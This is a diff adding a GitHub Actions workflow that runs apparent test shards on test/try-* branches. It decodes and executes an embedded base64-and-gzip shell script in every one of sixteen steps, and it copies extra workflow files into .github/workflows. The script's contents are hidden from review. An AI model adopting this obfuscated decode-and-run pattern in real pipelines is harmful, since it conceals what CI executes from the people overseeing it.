@@ -1,0 +1,137 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 40
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "mac 1: set  e  echo H4sICLvUN2sCA21hYy1wYXJ0cy5zaACdVU1z2zYQvetXvLK", "os": "macos-26-intel", "run": "set +e; echo H4sICLvUN2sCA21hYy1wYXJ0cy5zaACdVU1z2zYQvetXvLKwKTmmKCpO2oqmO25jNx65isd2JwfH9kAkJGJMEhwC+kit/PcuSCm2laaH8kACi92Hh4fd5Y/IeeyVvDK6q1Mc1iPIAjzLjnBYialYQk1ghDaaDFomAuPPsF+aZjKXxq6rQtQ+RwNYCLCL48vrOjBtFvQ+BI/TGhplpaYVz+26pO3UoujiAyFoI8pNEPFKJdkmqmoiLe4+tMIf0ryfjaFTtdBYpKISBLlx14YXiSYEbjCphPhb6C7Oihoy49rUMIMnWmtPmWUEonM6NhKpH7otLQxeiRCjiAUhhhF7tEcaeMGXEKdn5+eRe9e+JoShKM2pzIT+UByfzrLsHUWv6oVtw5WcFiI5Kz5yOvTHVBQjZYjz9Hde/CYsTIe5rTgBL8uWnOAGP8CbwDd56euuJYvb0BIvak2klTJAH69xgDd4GyJRmCrkKqHRosgUT7C7i3El+EMInQnSNnhj3QrRgnWtMb0YnnqxS9eXhRFVwTNffy5irFZ4hIhTBefy5Oqv82v0nRBiSTffD0FyTKSl/SIoRP6QyApe2UDbPZ/v4dl3N5M0dFjfwQrTivi5d1YodzP15vBOyMHq7eCogSp4TndqlibEdxGbgC3Qdby9axveaOywoYOIPiPnP+XFT/i5ljimdHmB0yi6Qc8pCRuryDQl5uIBzuhyp81GXtCJojYb0tfZOsm3wSQpgbY7pDyPWDvhRuDVju6EUNFGUJ8FXdbvMvY9MWI1K0wUrGdG5kLNTOSw187aVM0KOHcs+MQ2ljlRYQr9o90Ah/ATMfcLyuEQccR+DTEmLm084wOPyqZDtG7AYtKxh1ubdDQbw8sM3loDJVCTPiejd0/B7wc7fw52rjpggfXWiBX1FhY7L8BWm1Tg8CxZz/Nwenx2/ml1B3qepvc1/6ka3PS8X273BuRQ8kLGjj3PCvHMpnrgHfR6NEsFFYcX2PRtiWWpqGN5dRNrNUSbHja0vYiNBsR5QVWSWUWeXxMBGUrxBC7czqbLfXM+a5rn99SYbIBNCNe3nWl1wadCg8dGzsUqVnlZCa1VNfAfy4qKaQJnR8Oh8N4Xd72VrrfaR13crD0r7aXSmhZEQvvdPT4XlYXdG8D3radtZtqeIE3kzMiM0npi7/fr1X6ttRgyp1D6GZi047SWvJpqeBdo8sUWw5jTL4L8XJvvDgscOK6tH7cZHNDLxf22SluS1sXyLyLVRJGJifkfbNftqNf6B0pXecfQBgAA | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 16 'Kept|Keep|Line|Clock|Seen|Unseen|Days|DeletesOf|Database|Restore|Counted|Replaced|Emptied|Signed(Lines|Say)|Status|Truth|Lost' 4 6m", "shell": "bash"}, {"name": "mac 2:   second  set  e  echo H4sICLvUN2sCA21hYy1wYXJ0cy5zaACdVU1z2", "os": "macos-26-intel", "run": ": second; set +e; echo H4sICLvUN2sCA21hYy1wYXJ0cy5zaACdVU1z2zYQvetXvLKwKTmmKCpO2oqmO25jNx65isd2JwfH9kAkJGJMEhwC+kit/PcuSCm2laaH8kACi92Hh4fd5Y/IeeyVvDK6q1Mc1iPIAjzLjnBYialYQk1ghDaaDFomAuPPsF+aZjKXxq6rQtQ+RwNYCLCL48vrOjBtFvQ+BI/TGhplpaYVz+26pO3UoujiAyFoI8pNEPFKJdkmqmoiLe4+tMIf0ryfjaFTtdBYpKISBLlx14YXiSYEbjCphPhb6C7Oihoy49rUMIMnWmtPmWUEonM6NhKpH7otLQxeiRCjiAUhhhF7tEcaeMGXEKdn5+eRe9e+JoShKM2pzIT+UByfzrLsHUWv6oVtw5WcFiI5Kz5yOvTHVBQjZYjz9Hde/CYsTIe5rTgBL8uWnOAGP8CbwDd56euuJYvb0BIvak2klTJAH69xgDd4GyJRmCrkKqHRosgUT7C7i3El+EMInQnSNnhj3QrRgnWtMb0YnnqxS9eXhRFVwTNffy5irFZ4hIhTBefy5Oqv82v0nRBiSTffD0FyTKSl/SIoRP6QyApe2UDbPZ/v4dl3N5M0dFjfwQrTivi5d1YodzP15vBOyMHq7eCogSp4TndqlibEdxGbgC3Qdby9axveaOywoYOIPiPnP+XFT/i5ljimdHmB0yi6Qc8pCRuryDQl5uIBzuhyp81GXtCJojYb0tfZOsm3wSQpgbY7pDyPWDvhRuDVju6EUNFGUJ8FXdbvMvY9MWI1K0wUrGdG5kLNTOSw187aVM0KOHcs+MQ2ljlRYQr9o90Ah/ATMfcLyuEQccR+DTEmLm084wOPyqZDtG7AYtKxh1ubdDQbw8sM3loDJVCTPiejd0/B7wc7fw52rjpggfXWiBX1FhY7L8BWm1Tg8CxZz/Nwenx2/ml1B3qepvc1/6ka3PS8X273BuRQ8kLGjj3PCvHMpnrgHfR6NEsFFYcX2PRtiWWpqGN5dRNrNUSbHja0vYiNBsR5QVWSWUWeXxMBGUrxBC7czqbLfXM+a5rn99SYbIBNCNe3nWl1wadCg8dGzsUqVnlZCa1VNfAfy4qKaQJnR8Oh8N4Xd72VrrfaR13crD0r7aXSmhZEQvvdPT4XlYXdG8D3radtZtqeIE3kzMiM0npi7/fr1X6ttRgyp1D6GZi047SWvJpqeBdo8sUWw5jTL4L8XJvvDgscOK6tH7cZHNDLxf22SluS1sXyLyLVRJGJifkfbNftqNf6B0pXecfQBgAA | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 16 'Kept|Keep|Line|Clock|Seen|Unseen|Days|DeletesOf|Database|Restore|Counted|Replaced|Emptied|Signed(Lines|Say)|Status|Truth|Lost' 4 6m", "shell": "bash"}, {"name": "mac 3:   third  set  e  echo H4sICLvUN2sCA21hYy1wYXJ0cy5zaACdVU1z2z", "os": "macos-26-intel", "run": ": third; set +e; echo H4sICLvUN2sCA21hYy1wYXJ0cy5zaACdVU1z2zYQvetXvLKwKTmmKCpO2oqmO25jNx65isd2JwfH9kAkJGJMEhwC+kit/PcuSCm2laaH8kACi92Hh4fd5Y/IeeyVvDK6q1Mc1iPIAjzLjnBYialYQk1ghDaaDFomAuPPsF+aZjKXxq6rQtQ+RwNYCLCL48vrOjBtFvQ+BI/TGhplpaYVz+26pO3UoujiAyFoI8pNEPFKJdkmqmoiLe4+tMIf0ryfjaFTtdBYpKISBLlx14YXiSYEbjCphPhb6C7Oihoy49rUMIMnWmtPmWUEonM6NhKpH7otLQxeiRCjiAUhhhF7tEcaeMGXEKdn5+eRe9e+JoShKM2pzIT+UByfzrLsHUWv6oVtw5WcFiI5Kz5yOvTHVBQjZYjz9Hde/CYsTIe5rTgBL8uWnOAGP8CbwDd56euuJYvb0BIvak2klTJAH69xgDd4GyJRmCrkKqHRosgUT7C7i3El+EMInQnSNnhj3QrRgnWtMb0YnnqxS9eXhRFVwTNffy5irFZ4hIhTBefy5Oqv82v0nRBiSTffD0FyTKSl/SIoRP6QyApe2UDbPZ/v4dl3N5M0dFjfwQrTivi5d1YodzP15vBOyMHq7eCogSp4TndqlibEdxGbgC3Qdby9axveaOywoYOIPiPnP+XFT/i5ljimdHmB0yi6Qc8pCRuryDQl5uIBzuhyp81GXtCJojYb0tfZOsm3wSQpgbY7pDyPWDvhRuDVju6EUNFGUJ8FXdbvMvY9MWI1K0wUrGdG5kLNTOSw187aVM0KOHcs+MQ2ljlRYQr9o90Ah/ATMfcLyuEQccR+DTEmLm084wOPyqZDtG7AYtKxh1ubdDQbw8sM3loDJVCTPiejd0/B7wc7fw52rjpggfXWiBX1FhY7L8BWm1Tg8CxZz/Nwenx2/ml1B3qepvc1/6ka3PS8X273BuRQ8kLGjj3PCvHMpnrgHfR6NEsFFYcX2PRtiWWpqGN5dRNrNUSbHja0vYiNBsR5QVWSWUWeXxMBGUrxBC7czqbLfXM+a5rn99SYbIBNCNe3nWl1wadCg8dGzsUqVnlZCa1VNfAfy4qKaQJnR8Oh8N4Xd72VrrfaR13crD0r7aXSmhZEQvvdPT4XlYXdG8D3radtZtqeIE3kzMiM0npi7/fr1X6ttRgyp1D6GZi047SWvJpqeBdo8sUWw5jTL4L8XJvvDgscOK6tH7cZHNDLxf22SluS1sXyLyLVRJGJifkfbNftqNf6B0pXecfQBgAA | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 16 'Kept|Keep|Line|Clock|Seen|Unseen|Days|DeletesOf|Database|Restore|Counted|Replaced|Emptied|Signed(Lines|Say)|Status|Truth|Lost' 4 6m", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - name: part 1
+        if: always()
+        env:
+          PART: "1"
+        run: ${{ matrix.run }}
+      - name: part 2
+        if: always()
+        env:
+          PART: "2"
+        run: ${{ matrix.run }}
+      - name: part 3
+        if: always()
+        env:
+          PART: "3"
+        run: ${{ matrix.run }}
+      - name: part 4
+        if: always()
+        env:
+          PART: "4"
+        run: ${{ matrix.run }}
+      - name: part 5
+        if: always()
+        env:
+          PART: "5"
+        run: ${{ matrix.run }}
+      - name: part 6
+        if: always()
+        env:
+          PART: "6"
+        run: ${{ matrix.run }}
+      - name: part 7
+        if: always()
+        env:
+          PART: "7"
+        run: ${{ matrix.run }}
+      - name: part 8
+        if: always()
+        env:
+          PART: "8"
+        run: ${{ matrix.run }}
+      - name: part 9
+        if: always()
+        env:
+          PART: "9"
+        run: ${{ matrix.run }}
+      - name: part 10
+        if: always()
+        env:
+          PART: "10"
+        run: ${{ matrix.run }}
+      - name: part 11
+        if: always()
+        env:
+          PART: "11"
+        run: ${{ matrix.run }}
+      - name: part 12
+        if: always()
+        env:
+          PART: "12"
+        run: ${{ matrix.run }}
+      - name: part 13
+        if: always()
+        env:
+          PART: "13"
+        run: ${{ matrix.run }}
+      - name: part 14
+        if: always()
+        env:
+          PART: "14"
+        run: ${{ matrix.run }}
+      - name: part 15
+        if: always()
+        env:
+          PART: "15"
+        run: ${{ matrix.run }}
+      - name: part 16
+        if: always()
+        env:
+          PART: "16"
+        run: ${{ matrix.run }}
